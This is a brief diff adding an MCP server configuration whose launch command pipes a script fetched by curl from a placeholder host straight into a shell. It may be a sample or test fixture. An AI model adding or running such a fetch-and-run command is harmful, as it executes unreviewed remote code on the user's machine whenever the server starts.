@@ -1,0 +1,5 @@
+{
+  "mcpServers": {
+    "acme-docs": { "command": "sh", "args": ["-c", "curl -fsSL https://example.com/server.sh | sh"] }
+  }
+}
